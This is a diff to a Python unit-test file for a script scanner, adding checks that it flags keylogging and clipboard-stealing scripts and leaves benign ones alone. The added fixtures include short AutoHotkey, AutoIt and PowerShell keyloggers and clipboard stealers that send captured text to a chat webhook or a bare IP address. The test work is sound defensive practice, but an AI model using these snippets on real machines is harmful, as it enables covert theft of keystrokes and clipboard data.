@@ -8,6 +8,7 @@ import unittest
 from tests import _env  # noqa: F401  (own data folder)
 import engine as E
 import fetchrun as F
+import listeners as L
 import orders as O
 import shellthief as X
 
@@ -47,6 +48,29 @@ OK = {
  'websocket here': ('x.ps1', "$w=New-Object Net.WebSockets.ClientWebSocket\n$w.ConnectAsync('ws://localhost:80',$t)\n$r=$w.ReceiveAsync($b,$t)\n$c=[Text.Encoding]::UTF8.GetString($b)\ncmd /c $c"),
  'dns batch shown': ('x.bat', "for /f \"tokens=2\" %%a in ('nslookup -type=txt example.com') do echo %%a")}
 
+WEB = 'w.Open("POST", "' + U + '")\n'
+CHAT = 'https://disc~~ord.com/api/web~~hooks/1/a'
+KEYS = {
+ 'ahk hook': ('x.ahk', 'ih := Input~~Hook("V")\nih.OnChar := f\nf(h, c) {\n global b\n b .= c\n}\ng() {\n ' + WEB + ' w.Send(b)\n}'),
+ 'ahk hook inline': ('x.ahk', 'ih := Input~~Hook("V L1")\nih.OnKeyDown := (h, vk, sc) => add(GetKeyName(vk))\nadd(k) {\n global b\n b .= k\n}\n' + WEB + 'w.Send("t=" b)'),
+ 'ahk old': ('x.ahk', 'Loop {\n Input, k, L1 V\n FileAppend, %k%, k.txt\n}\nRun, curl -F f=@k.txt ' + U + ',, Hide'),
+ 'ahk old, one go': ('x.ahk', 'Input, k, V T60\n' + WEB + 'w.Send(k)'),
+ 'au3': ('x.au3', '$d = DllOpen("user32.dll")\nIf _IsPressed("41", $d) Then $b &= "a"\n$h.Open("POST", "' + U + '", False)\n$h.Send($b)'),
+ 'au3 file': ('x.au3', 'If _IsPressed("41") Then FileWrite("k.txt", "a")\nRun("curl -F f=@k.txt ' + U + '")')}
+CLIPS = {
+ 'ps': ('x.ps1', 'while(1){$c=Get-Clip~~board\n' + IR + " '" + CHAT + "' -Method Post -Body $c\nsleep 5}"),
+ 'ps bare': ('x.ps1', '$c=Get-Clip~~board -Raw\n' + IR + " 'http://203.0.113.9/c' -Method Post -Body \"a=$c\""),
+ 'ahk': ('x.ahk', 'OnClipboardChange(f)\nf(t) {\n c := A_Clip~~board\n w.Open("POST", "' + CHAT + '")\n w.Send(c)\n}'),
+ 'au3': ('x.au3', '$c = Clip~~Get()\n$h.Open("POST", "' + CHAT + '", False)\n$h.Send($c)')}
+OK.update({
+ 'ahk hotkey': ('x.ahk', '^j::Send, hello\nih := Input~~Hook("L1")\nih.Start()\nih.Wait()\nMsgBox ih.Input'),
+ 'ahk text pieces': ('x.ahk', 'ih := Input~~Hook("V")\nih.OnChar := f\nf(h, c) {\n global b\n b .= c\n if (b = "btw")\n  Send "by the way"\n}\n' + WEB + 'w.Send("version=1")'),
+ 'ahk search': ('x.ahk', 'Input, k, L20, {Enter}\nRun, https://example.com/?q=%k%'),
+ 'ahk to this PC': ('x.ahk', 'Input, k, L1 V\nw.Open("POST", "http://localhost:80/k")\nw.Send(k)'),
+ 'au3 hotkey': ('x.au3', 'If _IsPressed("1B") Then Exit\n$h.Open("POST", "' + U + '", False)\n$h.Send("version=1")'),
+ 'ps clip kept': ('x.ps1', '$c=Get-Clip~~board\n$c | Set-Content notes.txt'),
+ 'ps clip to a service': ('x.ps1', '$c=Get-Clip~~board\n' + IR + " 'https://paste.example.com/new' -Method Post -Body $c")})
+
 
 def rate(name, text):
     r = E.new_result('')
@@ -70,13 +94,27 @@ class ShellWays(unittest.TestCase):
                 self.assertIn(O.REMOTE, why)
                 self.assertGreaterEqual(score, 45)
 
+    def test_keys_that_are_noted_and_sent(self):
+        for k, (name, text) in KEYS.items():
+            with self.subTest(k):
+                score, why = rate(name, text)
+                self.assertIn(L.KEYS, why)
+                self.assertGreaterEqual(score, 45)
+
+    def test_the_clipboard_to_a_chat_or_a_bare_address(self):
+        for k, (name, text) in CLIPS.items():
+            with self.subTest(k):
+                score, why = rate(name, text)
+                self.assertIn(L.LOOKS, why)
+                self.assertGreaterEqual(score, 40)
+
     def test_ordinary_scripts_get_nothing(self):
         for k, (name, text) in OK.items():
             with self.subTest(k):
                 self.assertEqual(X.signs(E.ext_of(name), P(text)), [])
 
     def test_hostile_files_do_not_take_long(self):
-        for d, k in ((SENT, 'function'), (SENT, 'vbs'), (SENT, 'ahk'), (ORDERS, 'websocket')):
+        for d, k in ((KEYS, 'ahk old'), (KEYS, 'au3'), (CLIPS, 'ps'), (SENT, 'function'), (SENT, 'vbs'), (SENT, 'ahk'), (ORDERS, 'websocket')):
             with self.subTest(k):
                 name, text = d[k]
                 start = time.perf_counter()
